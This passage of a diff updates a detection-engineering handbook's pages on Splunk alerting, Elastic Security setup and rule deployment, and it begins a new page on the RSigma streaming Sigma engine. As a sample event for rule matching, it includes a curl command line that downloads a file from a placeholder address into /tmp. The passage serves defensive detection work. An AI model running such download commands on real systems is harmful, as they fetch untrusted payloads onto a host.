-| `medium` | 41 to 60 | Risk only, the bulk of behaviour rules |
-| `high` | 61 to 80 | Risk, and a finding if it fires alone |
-| `critical` | 81 to 100 | Finding immediately |
+A webhook's payload carries only the [first result row](https://help.splunk.com/en/splunk-enterprise/alert-and-respond/alerting-manual/9.4/configure-alert-actions/use-a-webhook-alert-action). Keep `alert.digest_mode = 0`, which runs the action once per result, or a search that finds ten hosts reports one of them. Since version 9.0 the URL also has to match the [webhook allow list](https://help.splunk.com/en/splunk-enterprise/alert-and-respond/alerting-manual/9.4/configure-webhook-allow-list), a regular expression in `alert_actions.conf`.
 
-Add the risk action as per-rule keys in `splunk.yml`. This stanza is hand-written in the shape contentctl generates for ESCU detections.
-
-```ini [savedsearches.conf (hand-written)]
-[Certutil download]
-action.risk = 1
-action.risk.param._risk_message = certutil downloaded a file on $dest$ as $user$
-action.risk.param._risk = [{"risk_object_field": "dest", "risk_object_type": "system", "risk_score": 50}, {"risk_object_field": "user", "risk_object_type": "user", "risk_score": 50}, {"threat_object_field": "process", "threat_object_type": "process"}]
+```ini [Hand-written: alert_actions.conf on the search head]
+[webhook]
+enable_allowlist = true
+allowlist.soar = ^https:\/\/hooks\.example\.com\/splunk$
 ```
 
-> [!FIELD] Splunk Threat Research, 2023
-> ESCU's risk incident rule [Windows Common Abused Cmd Shell Risk Behavior](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_common_abused_cmd_shell_risk_behavior.yml) fires when four or more distinct rules hit one host. Its notes call four or five "decent in a lab" and say it may need raising in production, so measure yours against a month of your own risk index.
-
-One rule firing a hundred times can still cross the threshold alone. Adopt the RBA community's [score stacking limit](https://github.com/splunk/rba/blob/main/docs/searches/limit_score_stacking.md), or count distinct rules instead of summing scores.
-
-<RiskExplorer />
-
-> [!TIP] Stop the sliding-window repeats
-> A rolling window fires the same host again as risk events arrive and age out. The RBA community's [deduplication method](https://github.com/splunk/rba/blob/main/docs/searches/deduplicate_notables.md) records `alert=yes` or `alert=no` per entity in a lookup and lets a finding through only when something about that entity changed.
-
-> [!TIP] Score threat objects by rarity
-> A command line seen on one laptop deserves more points than one seen on 400 servers. The [threat object prevalence](https://github.com/splunk/rba/blob/main/docs/searches/threat_object_prevalence.md) search runs `| from datamodel Risk.All_Risk` over at least 7 days and counts users, hosts and rules per threat object, so the incident rule can weight rare objects up.
+Turning the list on without an entry allows every URL. Set `alert.track = 1` in `splunk.yml` as well, so the alert stays on the Triggered Alerts page for the period in `alert.expires` when the webhook endpoint is down.
 
 ## Lookups or Sigma filters
 
@@ -6951,40 +7099,42 @@ Four of its habits are worth copying into your own rules.
 
 | In the detection file | Use |
 |---|---|
-| `type` | `TTP` creates findings, `Anomaly` only adds risk, `Hunting` runs by hand and `Correlation` reads the risk index |
+| `type` | `TTP` is meant to alert on its own and `Hunting` runs by hand. `Anomaly` and `Correlation` expect Enterprise Security's [risk index](https://detection.studio/docs/correlation#risk-based-alerting) |
 | `_filter` macro at the end | Ships as `search *`, so local allow-lists survive content updates |
-| `drilldown_searches` | The searches an analyst opens from the finding |
+| `drilldown_searches` | The searches an analyst opens from the alert |
 | `tests` | Replay recordings from [splunk/attack_data](https://github.com/splunk/attack_data) |
 
-Compare each converted Sigma rule with the ESCU detection for the same technique, such as [Windows File Download Via CertUtil](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_file_download_via_certutil.yml), and borrow its risk objects and drilldowns.
+Compare each converted Sigma rule with the ESCU detection for the same technique, such as [Windows File Download Via CertUtil](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_file_download_via_certutil.yml), and borrow its drilldowns.
 
 ## References
 
 - [pySigma Splunk backend](https://github.com/SigmaHQ/pySigma-backend-splunk)
 - [Splunk Add-on for Microsoft Windows](https://splunkbase.splunk.com/app/742)
 - [Splunk Add-on for Sysmon](https://splunkbase.splunk.com/app/5709)
-- [Splunk CIM overview](https://docs.splunk.com/Documentation/CIM/latest/User/Overview)
-- [Splunk CIM: Endpoint data model](https://docs.splunk.com/Documentation/CIM/latest/User/Endpoint)
-- [Splunk: Accelerate data models](https://docs.splunk.com/Documentation/Splunk/latest/Knowledge/Acceleratedatamodels)
-- [Splunk: tstats](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/Tstats)
-- [Splunk: Write better searches](https://docs.splunk.com/Documentation/Splunk/latest/Search/Writebettersearches)
-- [Splunk: Time modifiers (_index_earliest)](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/SearchTimeModifiers)
-- [Splunk: savedsearches.conf spec (8.2)](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/8.2/savedsearches.conf.spec)
-- [Splunk: Throttle alerts](https://docs.splunk.com/Documentation/Splunk/latest/Alert/ThrottleAlerts)
+- [Splunk CIM overview](https://help.splunk.com/en/data-management/common-information-model/8.9/introduction/overview-of-the-splunk-common-information-model)
+- [Splunk CIM: Endpoint data model](https://help.splunk.com/en/data-management/common-information-model/8.9/data-models/endpoint)
+- [Splunk: Accelerate data models](https://help.splunk.com/en/splunk-enterprise/manage-knowledge-objects/knowledge-management-manual/9.4/use-data-summaries-to-accelerate-searches/accelerate-data-models)
+- [Splunk: tstats](https://help.splunk.com/en/splunk-enterprise/search/spl-search-reference/9.4/search-commands/tstats)
+- [Splunk: Write better searches](https://help.splunk.com/en/splunk-enterprise/search/search-manual/9.4/optimizing-searches/write-better-searches)
+- [Splunk: Time modifiers (_index_earliest)](https://help.splunk.com/en/splunk-enterprise/search/spl-search-reference/9.4/time-format-variables-and-modifiers/time-modifiers)
+- [Splunk: savedsearches.conf spec (9.4)](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/savedsearches.conf.spec)
+- [Splunk: props.conf spec (9.4)](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/props.conf.spec)
+- [Splunk: transforms.conf spec (9.4)](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/transforms.conf.spec)
+- [Splunk: alert_actions.conf spec (9.4)](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/alert_actions.conf.spec)
+- [Splunk: Validated architectures, topology selection](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/topology-selection-guidance)
+- [Splunk: Validated architecture for the Splunk Operator](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/applied-svas/splunk-operator-for-kubernetes)
+- [Splunk: Syslog data collection](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/getting-data-in-forwarding-and-preprocessing/syslog-data-collection)
+- [Splunk: Configuration parameters and the data pipeline](https://help.splunk.com/en/data-management/splunk-enterprise-admin-manual/9.4/administer-splunk-enterprise-with-configuration-files/configuration-parameters-and-the-data-pipeline)
+- [Splunk Lantern: Configuring new source types](https://lantern.splunk.com/Splunk_Platform/Product_Tips/Data_Management/Configuring_new_source_types)
+- [Splunk: Use a webhook alert action](https://help.splunk.com/en/splunk-enterprise/alert-and-respond/alerting-manual/9.4/configure-alert-actions/use-a-webhook-alert-action)
+- [Splunk: Throttle alerts](https://help.splunk.com/en/splunk-enterprise/alert-and-respond/alerting-manual/9.4/manage-alert-trigger-conditions-and-throttling/throttle-alerts)
 - [Splunk: Schedule windows vs. skewing](https://www.splunk.com/en_us/blog/platform/schedule-windows-vs-skewing.html)
 - [Splunk: Are you skipping? Please read](https://www.splunk.com/en_us/blog/tips-and-tricks/are-you-skipping-please-read.html?locale=en_us)
-- [Splunk ES 8: Findings and intermediate findings](https://help.splunk.com/en/splunk-enterprise-security-8/administer/8.0/findings)
-- [Splunk RBA community repository](https://github.com/splunk/rba)
-- [Splunk RBA community: Limit score stacking](https://github.com/splunk/rba/blob/main/docs/searches/limit_score_stacking.md)
-- [Splunk RBA community: Deduplicate notable events](https://github.com/splunk/rba/blob/main/docs/searches/deduplicate_notables.md)
-- [Splunk RBA community: Threat object prevalence](https://github.com/splunk/rba/blob/main/docs/searches/threat_object_prevalence.md)
-- [Splunk contentctl](https://github.com/splunk/contentctl)
 - [Splunk contentctl: ESCU default TTP schedule](https://github.com/splunk/contentctl/blob/main/contentctl/templates/deployments/escu_default_configuration_ttp.yml)
 - [Splunk security_content (ESCU)](https://github.com/splunk/security_content)
 - [ESCU: wineventlog_security macro](https://github.com/splunk/security_content/blob/develop/macros/wineventlog_security.yml)
 - [ESCU: summariesonly_config macro](https://github.com/splunk/security_content/blob/develop/macros/summariesonly_config.yml)
 - [ESCU: Windows File Download Via CertUtil](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_file_download_via_certutil.yml)
-- [ESCU: Windows Common Abused Cmd Shell Risk Behavior](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_common_abused_cmd_shell_risk_behavior.yml)
 - [splunk/attack_data](https://github.com/splunk/attack_data)
 - [SigmaHQ threat hunting rules](https://github.com/SigmaHQ/sigma/tree/master/rules-threat-hunting)
 - [SigmaHQ: Suspicious Download Via Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_certutil_download.yml)
@@ -6996,18 +7146,109 @@ Compare each converted Sigma rule with the ESCU detection for the same technique
 
 # Elastic
 
-> ES|QL, EQL and Lucene on ECS data, hunting, rule schedules, exceptions, and where to run the rules.
+> Set up Elastic Security for alerting, then ES|QL, EQL and Lucene on ECS data, rule schedules, actions, exceptions and where to run the rules.
 
 Source: https://detection.studio/docs/elastic
 
 In Elastic, Windows data arrives under ECS (Elastic Common Schema) names in one data stream per integration, rules come in three query languages, and they run in Kibana's detection engine or ElastAlert 2. Each choice changes what a converted Sigma rule matches.
 
 > [!TIP] Page summary
+> - Check the eight [alerting requirements](#alerting-setup) before blaming a rule.
 > - Convert with the `ecs_windows` pipeline and replace `from *` with your data streams in a pipeline.
 > - Pick the language by job: EQL for string matching and sequences, ES|QL for counts and hunts.
 > - Pin pySigma-backend-elasticsearch 2.3.0 or later, and use `.caseless` fields for Lucene and KQL rules on Elastic Defend data.
-> - Convert with `-O loopback_time=4`, set `timestamp_override` to `event.ingested`, and import with the [rules API](#converted-rule-fixes).
+> - Convert with `-O loopback_time=4`, then set the indices, timestamp override and action with [one `jq` step](#indices-override-and-actions) before import.
 > - Keep lasting exclusions in Sigma filters, suppress noisy but correct rules on `host.name` and `user.name`, and mark `low` rules as building blocks.
+
+## Elastic architecture
+
+Elastic Agent collects and sends events, an ingest pipeline in Elasticsearch renames their fields, and Kibana's detection engine queries the stored result on a schedule. Matches become documents in an alerts index, and a connector sends them on.
+
+<Flow title="From a host to an alert" mode="push" :steps="[
+  { label: 'Elastic Agent', kind: 'service', sub: 'integration policy', etl: ['extract', 'buffer'], group: 'Host', icon: 'elastic' },
+  { label: 'Ingest pipeline', kind: 'service', sub: 'renames to ECS', via: 'bulk API', etl: ['transform'], group: 'Elasticsearch', icon: 'elastic' },
+  { label: 'Data stream', kind: 'store', sub: 'logs-windows.*', via: 'writes', etl: ['load'], group: 'Elasticsearch', icon: 'elastic' },
+  { label: 'Detection rule', kind: 'service', sub: 'runs every 5 minutes', via: 'queries', accent: true, group: 'Kibana', icon: 'elastic' },
+  { label: 'Connector', kind: 'action', sub: 'webhook, Slack, Jira', via: 'alerts' },
+]" />
+
+Elastic Defend is the exception, as it detects and blocks on the host itself. Its alerts arrive in `logs-endpoint.alerts-*`, and they reach the Alerts page only when the prebuilt [Endpoint Security rule](https://github.com/elastic/detection-rules/blob/main/rules/integrations/endpoint/elastic_endpoint_security.toml) is enabled to copy them there.
+
+## Common layouts
+
+Elastic publishes one [reference architecture](https://www.elastic.co/docs/deploy-manage/reference-architectures) that suits security data, and a set of [ingest architectures](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures) to feed it.
+
+| Published layout | Choose it when |
+|---|---|
+| [Hot/frozen cluster](https://www.elastic.co/docs/deploy-manage/reference-architectures/hotfrozen-high-availability) across three availability zones | You keep months of logs. Rules search the hot tier, which has replicas |
+| Elastic Agent straight to Elasticsearch | Hosts can reach the cluster. Start here |
+| Elastic Agent to [Logstash](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-ls) to Elasticsearch | You need a disk queue, extra enrichment or a second destination |
+| Elastic Agent to [Kafka](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-kafka-es) to Elasticsearch | Your company already runs Kafka as its message bus |
+
+### Layouts to avoid
+
+| Layout | Effect on detections | Replacement |
+|---|---|---|
+| One Elasticsearch node | A failure stops every rule and can lose data. Elastic [advises against it](https://www.elastic.co/docs/deploy-manage/production-guidance/availability-and-resilience/resilience-in-small-clusters) in production | Two data nodes and a tiebreaker, the smallest layout Elastic calls suitable |
+| Two Elasticsearch nodes | The cluster survives the loss of one particular node only | Add the tiebreaker node |
+| One Kibana instance | Rules run inside Kibana, so they stop whenever it restarts | A second instance, which [shares the rule queue](https://www.elastic.co/docs/deploy-manage/production-guidance/kibana-task-manager-scaling-considerations) and raises capacity |
+| Several ElastAlert replicas with the same rules | Every match alerts once per replica | [One instance per set of rules](#elastalert-or-elastic-security) |
+
+### Elastic on Kubernetes
+
+[Elastic Cloud on Kubernetes](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s) (ECK) is Elastic's operator for Elasticsearch, Kibana, Elastic Agent and Logstash. It handles rolling upgrades and TLS certificates, and it [generates the encryption keys](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s/k8s-kibana-advanced-configuration) that Kibana instances have to share. Back up that secret, because the API keys stored with your rules can't be read without it. ECK comes in a Basic and an Enterprise tier.
+
+## Alerting setup
+
+A converted rule alerts only when all eight of these are in place.
+
+| Requirement | Where it is set | When it is missing |
+|---|---|---|
+| Detections are [turned on](https://www.elastic.co/docs/solutions/security/detect-and-alert/turn-on-detections) | [Kibana and Elasticsearch settings](#turn-on-detections), then one visit per space | The Alerts page says "Let's set up your detection engine" |
+| Integrations collect the logs | The agent policy: System for the Security log, Windows for Sysmon and PowerShell, or Elastic Defend | The data stream doesn't exist, and the rule's last response is **Warning** |
+| The rule searches those streams | `index` in the rule, or `FROM` in [ES\|QL](#data-streams) | It succeeds with no alerts, or reads the whole cluster |
+| The rule's last editor may read them | That user's [role](https://www.elastic.co/docs/solutions/security/detect-and-alert/detections-privileges), as the rule runs on an API key with a copy of their rights | A warning about read privileges, or no alerts |
+| The window is wider than the ingest delay | [Interval, look-back and timestamp override](#interval-and-look-back) | Late events are skipped |
+| Data stays hot for a day | The lifecycle policy, with [at least 24 hours](https://www.elastic.co/docs/solutions/security/detect-and-alert/set-rule-data-sources) in the hot tier | Slow or failed runs once data moves to cold or frozen |
+| An action is attached | A connector, plus [`actions` in the rule](#indices-override-and-actions) | Alerts wait in Kibana until somebody opens the page |
+| Failed runs raise an alarm | The [Rule Monitoring tab](https://www.elastic.co/docs/solutions/security/detect-and-alert/monitor-rule-executions) and the [execution check](https://detection.studio/docs/detection-as-code/deployment#rule-executed) | A failed rule looks the same as a quiet one |
+
+> [!WARNING] The last person to save a rule lends it their rights
+> On Elastic Stack, saving a rule creates an API key from the editor's current privileges. If someone without access to `logs-endpoint.*` fixes a typo, the rule keeps running and stops matching. Import rules from CI as one service user whose role can read every source stream and use the connectors, and have that user save the rule again after its role changes. Turning a rule off and on [doesn't refresh the key](https://www.elastic.co/docs/troubleshoot/security/detection-rules).
+
+### Turn on detections
+
+Elastic Cloud needs only the visit to **Detection rules (SIEM)** by a user with enough rights, and Serverless has detections on from the start. A self-managed cluster also needs HTTPS between Elasticsearch and Kibana and these settings.
+
+```yaml [kibana.yml]
+xpack.encryptedSavedObjects.encryptionKey: '<at least 32 random characters>'
+```
+
+```yaml [elasticsearch.yml]
+xpack.security.enabled: true
+```
+
+Keep the encryption key in your secret store and use the same one on every Kibana node. After changing it, restart every detection rule, as Elastic's setup page asks. Repeat the visit to the rules page in each Kibana space that will hold rules.
+
+### Custom ingest pipelines
+
+Elastic's counterpart to Splunk's [props and transforms](https://detection.studio/docs/splunk#props-and-transforms) is the ingest pipeline. Leave an integration's own pipeline alone, as an upgrade replaces it. It calls a second pipeline named after the dataset with `@custom` on the end, if one exists. This one tags domain controllers, so a rule can filter on `labels.tier`.
+
+```json [Hand-written: PUT _ingest/pipeline/logs-system.security@custom]
+{
+  "processors": [
+    {
+      "set": {
+        "field": "labels.tier",
+        "value": "domain-controller",
+        "if": "ctx.host?.name != null && ctx.host.name.startsWith('dc-')"
+      }
+    }
+  ]
+}
+```
+
+A new field also needs a mapping in the component template of the same name. Elastic's [custom pipeline tutorial](https://www.elastic.co/docs/reference/fleet/data-streams-pipeline-tutorial) covers both, and [troubleshooting ingest pipelines](https://www.elastic.co/docs/troubleshoot/elasticsearch/troubleshoot-ingest-pipelines) shows how to add `event.ingested` to data from your own shippers.
 
 ## ECS fields
 
@@ -7266,7 +7507,7 @@ A rule that **Runs every** 5 minutes with 1 minute of **Additional look-back tim
 | Kibana down for an hour | Every rule has a gap | [Fill rule gaps](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/fill-rule-gaps.md) manually or automatically |
 | Aggregating ES\|QL with long look-back | Overlap is counted twice | Keep look-back short, or suppress by the `BY` fields |
 
-In [elastic/detection-rules](https://github.com/elastic/detection-rules/tree/main/rules/windows), 484 of the 505 Windows rules search `now-9m` on a 5 minute interval, and 444 set `timestamp_override = "event.ingested"`, while the converter's `siem_rule` formats default to 1 minute of look-back and no override, so set the schedule with backend options and add the override in the deployment step that sets your index patterns.
+In [elastic/detection-rules](https://github.com/elastic/detection-rules/tree/main/rules/windows), 484 of the 505 Windows rules search `now-9m` on a 5 minute interval, and 444 set `timestamp_override = "event.ingested"`, while the converter's `siem_rule` formats default to 1 minute of look-back and no override, so set the schedule with backend options and add the override in the [next step](#indices-override-and-actions).
 
 ```bash
 sigma convert -t esql -p ecs_windows -f siem_rule_ndjson \
@@ -7274,6 +7515,28 @@ sigma convert -t esql -p ecs_windows -f siem_rule_ndjson \
 ```
 
 **Max alerts per run** (`max_signals`, default 100) also limits each run, capped by the Kibana setting `xpack.alerting.rules.run.alerts.max` and, in ES|QL, the query's `LIMIT`. A rule matching thousands of hosts in a worm outbreak stops at 100, so raise it for the few rules that should fire fleet-wide, such as ransomware precursors.
+
+## Indices, override and actions
+
+The converter leaves three settings for you. Its Lucene and EQL rules search a default list of index patterns, no format sets a timestamp override, and every rule has `"actions": []`. Create the connector in Kibana first, then pass its ID to this filter, which finishes a file of `process_creation` rules.
+
+```jq [Hand-written: finish.jq]
+.timestamp_override = "event.ingested"
+| if has("index") then .index = $streams else . end
+| .actions = [{
+    id: $connector, action_type_id: ".webhook", group: "default",
+    params: {body: "{\"rule\": \"{{context.rule.name}}\", \"alerts\": {{state.signals_count}}}"},
+    frequency: {summary: true, notifyWhen: "onActiveAlert", throttle: null}
+  }]
+```
+
+```bash
+jq -c --arg connector "$CONNECTOR_ID" \
+  --argjson streams '["logs-windows.sysmon_operational-*", "logs-endpoint.events.process-*"]' \
+  -f finish.jq rules.ndjson > rules.ready.ndjson
+```
+
+With `summary: true` the webhook gets one message per run that found something. Use `summary: false` for one per alert. An action added in the Kibana form is lost at the next deployment, as an import that overwrites a rule [replaces its actions](https://www.elastic.co/docs/solutions/security/detect-and-alert/manage-detection-rules) with the ones in the file. Actions also need a [paid tier](#elastalert-or-elastic-security).
 
 ## Converted rule fixes
 
@@ -7291,7 +7554,7 @@ This command, from Kibana's own [import script](https://github.com/elastic/kiban
 ```bash
 curl -u "$KIBANA_USER:$KIBANA_PASSWORD" -H 'kbn-xsrf: true' -H 'elastic-api-version: 2023-10-31' \
   -X POST "$KIBANA_URL/api/detection_engine/rules/_import?overwrite=true" \
-  --form file=@rules.ndjson
+  --form file=@rules.ready.ndjson
 ```
 
 ## Exceptions or Sigma filters
@@ -7400,7 +7663,7 @@ A [building block rule](https://github.com/elastic/docs-content/blob/main/soluti
 
 ```bash
 jq -c 'if .severity == "low" then . + {building_block_type: "default"} else . end' \
-  rules.ndjson > rules.bb.ndjson
+  rules.ready.ndjson > rules.bb.ndjson
 ```
 
 Keep the downstream rule in Sigma too, as a [correlation](https://detection.studio/docs/correlation#chaining-weak-signals) over the base rules, so the logic that combines the signals is reviewed alongside them.
@@ -7410,6 +7673,8 @@ Keep the downstream rule in Sigma too, as a [correlation](https://detection.stud
 [ElastAlert 2](https://github.com/jertel/elastalert2) is an Apache 2.0 Python service that queries the cluster on a schedule and sends matches to more than 40 [alerters](https://github.com/jertel/elastalert2/blob/master/docs/source/alerts.rst). People choose it for alert routing without a paid licence, YAML rules in git, the `flatline` and `spike` rule types, and OpenSearch. The original Yelp ElastAlert is [archived](https://github.com/YelpArchive/elastalert).
 
 Elastic Security has more than 1,000 prebuilt rules, a triage queue and gap monitoring, and it runs EQL sequences and ES|QL `STATS`, which ElastAlert doesn't. ElastAlert is one more service to run, and its [FAQ](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst) warns that an Elasticsearch 8 upgrade means recreating its writeback indices. Prebuilt rules work on Basic, but [rule actions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) to Slack, Jira or PagerDuty, suppression and machine learning rules need a paid tier.
+
+ElastAlert has worked well for years as a single process, but it doesn't scale horizontally. Its maintainers describe each instance as [independent of the others](https://github.com/jertel/elastalert2/discussions/938), so two replicas with the same rules [send every alert twice](https://github.com/jertel/elastalert2/discussions/451). Leave the Helm chart's `replicaCount` at 1 and raise [`max_threads`](https://github.com/jertel/elastalert2/blob/master/docs/source/configuration.rst) from its default of 10 first. When one process can't keep up, split the rules between instances and give each its own `writeback_index`, as an instance also resends any unsent alert it finds in that index for a rule it knows.
 
 On Elastic's own stack, run detections in Elastic Security and, on the free tier, add ElastAlert 2 as a notifier on `.alerts-security.alerts-*`, as CISA's [Logging Made Easy](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md) does. Use ElastAlert 2 as the engine only on OpenSearch, on a platform built on it such as [Security Onion](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst), or for `flatline` and `spike`, and generate those rules from Sigma so you can move again.
 
@@ -7470,6 +7735,15 @@ The backend supports `event_count` and `value_count` correlations over one base 
 
 ## References
 
+- [Elastic: Reference architectures](https://www.elastic.co/docs/deploy-manage/reference-architectures)
+- [Elastic: Resilience in small clusters](https://www.elastic.co/docs/deploy-manage/production-guidance/availability-and-resilience/resilience-in-small-clusters)
+- [Elastic Cloud on Kubernetes](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s)
+- [Elastic: Turn on detections](https://www.elastic.co/docs/solutions/security/detect-and-alert/turn-on-detections)
+- [Elastic: Detections privileges](https://www.elastic.co/docs/solutions/security/detect-and-alert/detections-privileges)
+- [Elastic: Set rule data sources](https://www.elastic.co/docs/solutions/security/detect-and-alert/set-rule-data-sources)
+- [Elastic: Monitor rule executions](https://www.elastic.co/docs/solutions/security/detect-and-alert/monitor-rule-executions)
+- [Elastic: Troubleshoot detection rules](https://www.elastic.co/docs/troubleshoot/security/detection-rules)
+- [Elastic: Customize data with ingest pipelines](https://www.elastic.co/docs/reference/fleet/data-streams-pipeline-tutorial)
 - [Kibana: import_rules.sh example](https://github.com/elastic/kibana/blob/main/x-pack/solutions/security/plugins/security_solution/server/lib/detection_engine/scripts/import_rules.sh)
 - [ES|QL: LIKE](https://www.elastic.co/docs/reference/query-languages/esql/functions-operators/operators#esql-like)
 - [EQL syntax](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/eql/eql-syntax.md)
@@ -9713,6 +9987,234 @@ When the case is over, write the useful queries as Sigma in the [Studio](https:/
 - [WithSecure Labs: Chainsaw](https://labs.withsecure.com/tools/chainsaw)
 
 
+# RSigma
+
+> Match Sigma rules on a live log stream without a SIEM, and avoid the default settings that fire the wrong rules or lose one.
+
+Source: https://detection.studio/docs/rsigma
+
+> [!TIP] Page summary
+> - Turn on `--logsource-routing` and tag each event with its product, or Windows rules fire on Linux events.
+> - Start the daemon with `--strict-rules`, so a broken file can't remove a rule from it.
+> - Save correlation counts with `--state-db`, and name your time field with `--timestamp-field`.
+> - Keep a file of detections next to the webhook, which can drop alerts.
+> - Test the rule folder with `rsigma rule backtest` on each pull request.
+
+[RSigma](https://github.com/timescale/rsigma) evaluates Sigma rules on events as they arrive, with no query language in between. It suits logs that stay out of your SIEM, such as high-volume sources you can't afford to index, and teams that have no SIEM. Events aren't stored. Send the same logs to object storage or a [data lake](https://detection.studio/docs/datalake), or you'll have an alert and nothing to investigate it with. The Studio and the test events in this handbook run on the same engine.
+
+The commands below ran on version 0.31.0. Pin the version and read the changelog before you upgrade, as recent releases changed defaults such as the listening address.
+
+## Log shipper to alert
+
+<Flow title="Events matched before storage" mode="push" :steps="[
+  { label: 'Log shipper', kind: 'service', sub: 'Alloy, Vector, Fluent Bit', etl: ['extract', 'transform'], group: 'Host' },
+  { label: 'RSigma daemon', kind: 'service', sub: 'rules held in memory', via: 'OTLP or HTTP', accent: true, icon: 'rsigma', group: 'Detection server' },
+  { label: 'Detections', kind: 'action', sub: 'a file for each match, a webhook for the urgent ones', via: 'JSON' },
+]" />
+
+The daemon loads the rule folder, listens for events over HTTP and [OTLP](https://github.com/timescale/rsigma/blob/main/docs/content/guide/otlp-integration.md), and writes one JSON line per detection.
+
+```bash
+rsigma engine daemon -r rules/ --strict-rules \
+  --input http --api-addr 127.0.0.1:9090 \
+  --logsource-routing --event-logsource product=linux \
+  --state-db /var/lib/rsigma/state.db --suppress 5m \
+  --output file:///var/log/rsigma/detections.ndjson \
+  --webhook webhooks.yml --include-event \
+  --dlq file:///var/log/rsigma/undelivered.ndjson
+```
+
+Set `--input` yourself. The default is `stdin`, which systemd closes at once, and the daemon then exits. On any address but loopback it refuses to start without TLS and a token. Whoever can post events can also trigger alerts. The project documents a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md).
+
+A new rule sees only events that arrive after it loads. To look back, run `rsigma engine eval -r rules/ -e @events.ndjson` over the stored logs.
+
+## Log source routing
+
+With all of SigmaHQ's `rules/` folder loaded and default settings, this event from a Linux server matches six rules.
+
+```json
+{"product": "linux", "category": "process_creation", "Image": "/usr/bin/curl", "CommandLine": "curl -k https://192.0.2.10/x -o /tmp/x"}
+```
+
+| Rule that fired | Written for |
+| --- | --- |
+| Curl Usage on Linux | Linux process creation |
+| Usage Of Web Request Commands And Cmdlets | Windows process creation |
+| Execution of Suspicious File Type Extension | Windows process creation |
+| Execution Of Non-Existing File | Windows process creation |
+| Potential Defense Evasion Via Raw Disk Access By Uncommon Tools | Sysmon event 9 |
+| Publicly Accessible RDP Service | Zeek RDP logs |
+
+Before reading on, try to work out why the last one matches an event with no network fields.
+
+> [!SUCCESS]- Show the answer
+> RSigma ignores `logsource` unless you turn routing on, so each rule runs on each event. The Zeek rule selects connections whose source address is outside a list of private ranges, using `not`. An event with no source address passes that test. [Field availability](https://detection.studio/docs/field-availability) covers negated conditions on missing fields.
+
+`--logsource-routing` skips a rule when its product, category or service conflicts with the event's. The same event then matches only the first rule. Events without tags still run against each rule. Have the shipper add `product`, or run one daemon per source with `--event-logsource product=linux`, as the command above does for a fleet of Linux servers that all send to the same address.
+
+## Field mapping
+
+RSigma reads pySigma [pipeline files](https://detection.studio/docs/data-quality/field-mapping), and ships `ecs_windows`, `ecs_linux` and `sysmon`. Without the right one, a rule finds none of its fields and stays quiet. `engine explain` shows which part of a rule failed on one event.
+
+```bash
+rsigma engine explain -r rules/whoami.yml \
+  -e '{"process": {"command_line": "whoami /all"}}'
+```
+
+```text
+Whoami with /all (1b0d3c6e-5a2f-4c8e-9d1b-7f3a2c4e6d10): NO MATCH
+  FAIL selection
+    FAIL Image|endswith "\\whoami.exe" (field absent)
+    FAIL CommandLine|one_of " [\\-/\\x{2013}\\x{2014}\\x{2015}]all" (field absent)
+```
+
+Adding `-p ecs_windows` maps both fields to ECS names. For the whole rule folder, start the daemon with `--observe-fields` and read `/api/v1/fields/missing` after a day. It lists the fields your rules read and your events don't carry, with the rules that need each one.
+
+EVTX files and raw syslog need a further step before SigmaHQ rules match them.
+
+| Input | What you get | Fix |
+| --- | --- | --- |
+| EVTX files | Fields sit under `Event.EventData`, so SigmaHQ's own `whoami /priv` recording matches nothing | `--jq '.Event \| .EventData + {EventID: .System.EventID, Channel: .System.Channel}'` |
+| Syslog lines | `hostname`, `appname` and the text, with no user or address field | Extract `src_ip` and `user` in the shipper before a [correlation](https://detection.studio/docs/correlation) groups by them |
+
+## Correlation state
+
+The daemon counts in a sliding window for each `group-by` value and evaluates it on each event. The examples here use this rule.
+
+```yaml
+title: sshd failed password
+id: 3d2f5e80-7c41-4eaf-9f3d-915c4e608f32
+name: sshd_failed_password
+logsource:
+  product: linux
+  service: sshd
+detection:
+  selection:
+    message|contains: 'Failed password'
+  condition: selection
+level: low
+---
+title: SSH password guessing
+id: 4e306f91-8d52-4fb0-a04e-a26d5f719043
+correlation:
+  type: event_count
+  rules:
+    - sshd_failed_password
+  group-by:
+    - src_ip
+  timespan: 5m
+  condition:
+    gte: 5
+level: high
+```
+
+Before reading on, look at these five events, one failure a day, and try to say why RSigma reports password guessing within five minutes.
+
+```json
+{"time": "2026-11-01T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-02T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-03T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
+{"time": "2026-11-04T10:00:00Z", "src_ip": "192.0.2.44", "message": "Failed password for root"}
